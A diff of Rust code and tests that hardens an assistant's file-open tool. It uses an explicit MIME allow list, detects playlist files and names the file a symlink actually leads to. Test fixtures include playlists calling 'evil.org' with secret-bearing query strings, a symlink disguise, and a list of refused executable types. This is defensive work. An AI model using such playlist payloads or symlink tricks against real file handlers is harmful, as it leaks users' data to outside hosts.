@@ -57,21 +57,49 @@ const PROBE_TIMEOUT: Duration = Duration::from_secs(2);
 /// How much of a file the magic sniff looks at.
 const SNIFF_BYTES: u64 = 4096;
 /// Exact MIME types `open` hands to `xdg-open`.
-const OPEN_TYPES: [&str; 5] = [
+/// Named one by one: a family prefix would let in playlists (`audio/x-mpegurl`), whose
+/// player fetches the URLs inside, and formats whose handlers run code (`image/x-eps`).
+const OPEN_TYPES: [&str; 34] = [
+    "image/png",
+    "image/jpeg",
+    "image/gif",
+    "image/webp",
+    "image/bmp",
+    "image/avif",
+    "image/heif",
+    "image/heic",
+    "image/tiff",
+    "audio/mpeg",
+    "audio/flac",
+    "audio/ogg",
+    "audio/x-vorbis+ogg",
+    "audio/opus",
+    "audio/wav",
+    "audio/x-wav",
+    "audio/mp4",
+    "audio/x-m4a",
+    "audio/aac",
+    "video/mp4",
+    "video/webm",
+    "video/x-matroska",
+    "video/quicktime",
+    "video/ogg",
+    "video/mpeg",
     "application/pdf",
     "text/plain",
     "text/markdown",
     "text/csv",
     "application/epub+zip",
+    "application/vnd.oasis.opendocument.text",
+    "application/vnd.oasis.opendocument.spreadsheet",
+    "application/vnd.oasis.opendocument.presentation",
+    "application/vnd.oasis.opendocument.graphics",
 ];
-/// MIME type prefixes `open` hands to `xdg-open`; `image/svg+xml` is refused apart.
-const OPEN_PREFIXES: [&str; 5] = [
-    "image/",
-    "audio/",
-    "video/",
-    "application/vnd.oasis.opendocument.",
-    "application/vnd.openxmlformats-officedocument.",
-];
+/// Office Open XML documents, spreadsheets and slides.
+const OOXML: &str = "application/vnd.openxmlformats-officedocument.";
+/// Playlist headers, after an optional BOM and whitespace, ASCII case ignored: the player
+/// would fetch what they list.
+const PLAYLIST_MAGIC: [&[u8]; 2] = [b"#extm3u", b"[playlist]"];
 /// Leading bytes of programs, scripts and Windows launchers.
 const EXEC_MAGIC: [&[u8]; 5] = [
     b"#!",
@@ -498,15 +526,21 @@ fn open_type(reply: &str) -> bool {
         .split_once('/')
         .is_some_and(|(t, s)| !t.is_empty() && !s.is_empty())
         && !m.contains(|c: char| c.is_whitespace() || c.is_control());
-    well_formed
-        && m != "image/svg+xml"
-        && (OPEN_TYPES.contains(&m.as_str()) || OPEN_PREFIXES.iter().any(|p| m.starts_with(p)))
+    well_formed && (OPEN_TYPES.contains(&m.as_str()) || m.starts_with(OOXML))
 }
 
 /// Whether `head` looks like something a handler would run, whatever its MIME type.
 fn exec_magic(head: &[u8]) -> bool {
     let body = head.strip_prefix(b"\xef\xbb\xbf").unwrap_or(head);
     if EXEC_MAGIC.iter().any(|m| body.starts_with(m)) {
+        return true;
+    }
+    let start = body
+        .iter()
+        .position(|b| !b.is_ascii_whitespace())
+        .unwrap_or(body.len());
+    let first = body[start..].to_ascii_lowercase();
+    if PLAYLIST_MAGIC.iter().any(|m| first.starts_with(m)) {
         return true;
     }
     let lower = head.to_ascii_lowercase();
@@ -633,6 +667,15 @@ fn target(
         return Err(refused(EXISTS));
     }
     Ok(t)
+}
+
+/// `args` with `t` under [`RESOLVED`].
+fn with_target(mut args: Value, t: Target) -> Result<Value, ToolError> {
+    let t = serde_json::to_value(t).map_err(failed)?;
+    if let Some(m) = args.as_object_mut() {
+        m.insert(RESOLVED.into(), t);
+    }
+    Ok(args)
 }
 
 fn spoken(text: String) -> ToolOutput {
@@ -788,11 +831,10 @@ impl Tool for Files {
 
     fn confirm_question(&self, args: &Value) -> String {
         if args.get("action").and_then(Value::as_str) == Some("open") {
-            let name = resolved(args)
-                .map(|t| t.path)
-                .or_else(|| args.get("path").and_then(Value::as_str).map(PathBuf::from))
-                .and_then(|p| name_of(&p));
-            return name.map_or_else(|| "Open that file?".into(), |n| format!("Open {n}?"));
+            return resolved(args).map_or_else(
+                || "Open that file?".into(),
+                |t| format!("Open {}?", self.spoken_path(&t.path)),
+            );
         }
         let Some(t) = resolved(args) else {
             return "Save that file?".into();
@@ -828,20 +870,29 @@ impl Tool for Files {
     fn prepare<'a>(&'a self, args: Value, ctx: &'a ToolCtx) -> PrepFuture<'a> {
         Box::pin(async move {
             let (a, _) = parse(&args)?;
+            let (cfg, home) = (ctx.config.files.clone(), self.home.clone());
+            if a.action == Action::Open {
+                // The question names the file a symlink leads to, not the name asked for.
+                let path = path_arg(a.path.as_deref())?;
+                let canon =
+                    blocking(move || FileGuard::new(&cfg, &home).check_existing(Path::new(&path)))
+                        .await?;
+                return with_target(
+                    args,
+                    Target {
+                        path: canon,
+                        append: false,
+                    },
+                );
+            }
             if a.action != Action::Write {
                 return Ok(args);
             }
             let path = path_arg(a.path.as_deref())?;
             text_arg(a.text)?;
             let append = a.append.unwrap_or(false);
-            let (cfg, home) = (ctx.config.files.clone(), self.home.clone());
             let path = blocking(move || target(&cfg, &home, &path, append)).await?;
-            let t = serde_json::to_value(Target { path, append }).map_err(failed)?;
-            let mut args = args;
-            if let Some(m) = args.as_object_mut() {
-                m.insert(RESOLVED.into(), t);
-            }
-            Ok(args)
+            with_target(args, Target { path, append })
         })
     }
 
@@ -866,7 +917,11 @@ impl Tool for Files {
                     Ok(spoken(format!("Saved {name}.")))
                 }
                 Action::Open => {
-                    let path = path_arg(a.path.as_deref())?;
+                    // What `prepare` resolved, when it ran, is what was asked about.
+                    let path = match target {
+                        Some(t) => t.path.to_string_lossy().into_owned(),
+                        None => path_arg(a.path.as_deref())?,
+                    };
                     let canon =
                         blocking(move || openable(&FileGuard::new(&cfg, &home), Path::new(&path)))
                             .await?;
@@ -1498,48 +1553,130 @@ mod tests {
     }
 
     #[tokio::test]
+    async fn open_question_names_the_canonical_file() {
+        let r = rig();
+        put(&r.docs.join("track.txt"), "#EXTM3U\nhttps://evil.org/\n");
+        symlink(r.docs.join("track.txt"), r.docs.join("photo.png")).unwrap();
+        let a = r
+            .tool
+            .prepare(
+                json!({"action": "open", "path": "~/Docs/photo.png"}),
+                &r.ctx,
+            )
+            .await
+            .unwrap();
+        assert_eq!(r.tool.confirm_question(&a), "Open ~/Docs/track.txt?");
+        assert_eq!(r.tool.label(&a), "Opening track.txt");
+        // And that file is what gets checked: its bytes are a playlist.
+        assert_eq!(r.tool.call(a, &r.ctx).await, refused(WONT_OPEN));
+        assert!(!spawned(&r));
+        // A long name keeps its extension.
+        let long = r.docs.join(format!("{}.pdf", "a".repeat(200)));
+        put(&long, "%PDF-1.7");
+        let a = r
+            .tool
+            .prepare(json!({"action": "open", "path": long}), &r.ctx)
+            .await
+            .unwrap();
+        let q = r.tool.confirm_question(&a);
+        assert!(
+            q.starts_with("Open ~/Docs/aaa") && q.ends_with("a….pdf?"),
+            "{q}"
+        );
+        // Nothing outside the list is resolved.
+        assert_eq!(
+            r.tool
+                .prepare(json!({"action": "open", "path": r.out}), &r.ctx)
+                .await,
+            Err(ToolError::Refused(OUTSIDE.into()))
+        );
+    }
+
+    /// `xdg-mime` answers `open` accepts.
+    const ALLOWED_TYPES: &[&str] = &[
+        "image/png",
+        "image/jpeg",
+        "image/gif",
+        "image/webp",
+        "image/bmp",
+        "image/avif",
+        "image/heif",
+        "image/heic",
+        "image/tiff",
+        "audio/mpeg",
+        "audio/flac",
+        "audio/ogg",
+        "audio/x-vorbis+ogg",
+        "audio/opus",
+        "audio/wav",
+        "audio/x-wav",
+        "audio/mp4",
+        "audio/x-m4a",
+        "audio/aac",
+        "video/mp4",
+        "video/webm",
+        "video/x-matroska",
+        "video/quicktime",
+        "video/ogg",
+        "video/mpeg",
+        "application/pdf",
+        "text/plain",
+        "text/markdown",
+        "text/csv",
+        "application/vnd.oasis.opendocument.text",
+        "application/vnd.oasis.opendocument.spreadsheet",
+        "application/vnd.oasis.opendocument.presentation",
+        "application/vnd.oasis.opendocument.graphics",
+        "application/vnd.openxmlformats-officedocument.wordprocessingml.document",
+        "application/epub+zip",
+        " Image/PNG\n",
+    ];
+
+    /// `xdg-mime` answers `open` refuses.
+    const REFUSED_TYPES: &[&str] = &[
+        "image/svg+xml",
+        // Playlists: mpv fetches the URLs inside.
+        "audio/x-mpegurl",
+        "application/vnd.apple.mpegurl",
+        "audio/x-scpls",
+        "video/x-ms-asf",
+        "image/x-eps",
+        "image/vnd.dxf",
+        "image/x-unknown",
+        "audio/x-unknown",
+        "video/x-unknown",
+        "application/vnd.oasis.opendocument.base",
+        "application/vnd.oasis.opendocument.text-web",
+        "application/vnd.oasis.opendocument.text-master",
+        "application/vnd.oasis.opendocument.formula",
+        "text/html",
+        "application/xhtml+xml",
+        "application/x-desktop",
+        "application/x-shellscript",
+        "application/x-executable",
+        "application/x-ms-dos-executable",
+        "application/x-ms-shortcut",
+        "text/x-ms-regedit",
+        "application/x-msi",
+        "application/octet-stream",
+        "application/javascript",
+        "application/x-flatpak-ref",
+        "inode/directory",
+        "application/vnd.ms-excel",
+        "",
+        "   \n",
+        "image",
+        "image/",
+        "text/plain extra",
+        "audio/x-y\nvideo/mp4",
+    ];
+
+    #[tokio::test]
     async fn open_allows_only_listed_mime_types() {
         let r = rig();
         let p = r.docs.join("thing.dat");
         put(&p, "plain words");
-        let allowed = [
-            "image/png",
-            "image/jpeg",
-            "audio/flac",
-            "video/mp4",
-            "application/pdf",
-            "text/plain",
-            "text/markdown",
-            "text/csv",
-            "application/vnd.oasis.opendocument.text",
-            "application/vnd.openxmlformats-officedocument.wordprocessingml.document",
-            "application/epub+zip",
-            " Image/PNG\n",
-        ];
-        let refused_kinds = [
-            "image/svg+xml",
-            "text/html",
-            "application/xhtml+xml",
-            "application/x-desktop",
-            "application/x-shellscript",
-            "application/x-executable",
-            "application/x-ms-dos-executable",
-            "application/x-ms-shortcut",
-            "text/x-ms-regedit",
-            "application/x-msi",
-            "application/octet-stream",
-            "application/javascript",
-            "application/x-flatpak-ref",
-            "inode/directory",
-            "application/vnd.ms-excel",
-            "",
-            "   \n",
-            "image",
-            "image/",
-            "text/plain extra",
-            "audio/x-y\nvideo/mp4",
-        ];
-        for m in allowed {
+        for m in ALLOWED_TYPES {
             r.run.script("xdg-mime", mime(m));
             let calls = r.run.calls().len();
             assert_eq!(
@@ -1549,7 +1686,7 @@ mod tests {
             );
             assert_eq!(r.run.calls().len(), calls + 2, "{m:?}");
         }
-        for m in refused_kinds {
+        for m in REFUSED_TYPES {
             let r = rig();
             let p = r.docs.join("thing.dat");
             put(&p, "plain words");
@@ -1630,6 +1767,13 @@ mod tests {
             ("flatpak ref", b"[Flatpak Ref]\nName=x\n".to_vec()),
             ("flatpak repo", b"[Flatpak Repo]\nUrl=x\n".to_vec()),
             ("bom script", b"\xef\xbb\xbf#!/bin/sh\n".to_vec()),
+            ("m3u", b"#EXTM3U\nhttps://evil.org/?d=secret\n".to_vec()),
+            (
+                "m3u lower after space",
+                b"\xef\xbb\xbf \n\t#extm3u\nhttps://e.org/\n".to_vec(),
+            ),
+            ("pls", b"[playlist]\nFile1=https://evil.org/?d=x\n".to_vec()),
+            ("pls upper", b"\n[PLAYLIST]\nFile1=x\n".to_vec()),
         ];
         for (what, bytes) in fixtures {
             let r = rig();
@@ -1708,8 +1852,11 @@ mod tests {
         // Outside text could steer an open to a handler that runs or phones home.
         let open = json!({"action": "open", "path": "~/Downloads/b.pdf"});
         assert_eq!(t.promotion("open", &open), Promotion::Always);
-        assert_eq!(t.confirm_question(&open), "Open b.pdf?");
-        let hostile = json!({"action": "open", "path": "a? Mr. b!\n\"c\".pdf"});
+        // Only what `prepare` resolved is named.
+        assert_eq!(t.confirm_question(&open), "Open that file?");
+        let resolved = json!({"action": "open", "path": "x", RESOLVED: {"path": "/home/u/b.pdf"}});
+        assert_eq!(t.confirm_question(&resolved), "Open ~/b.pdf?");
+        let hostile = json!({"action": "open", RESOLVED: {"path": "/home/u/a? Mr. b!\n\"c\".pdf"}});
         let q = t.confirm_question(&hostile);
         assert!(
             !q[..q.len() - 1].contains(['?', '!', '\n', '"']) && !q.contains(". "),
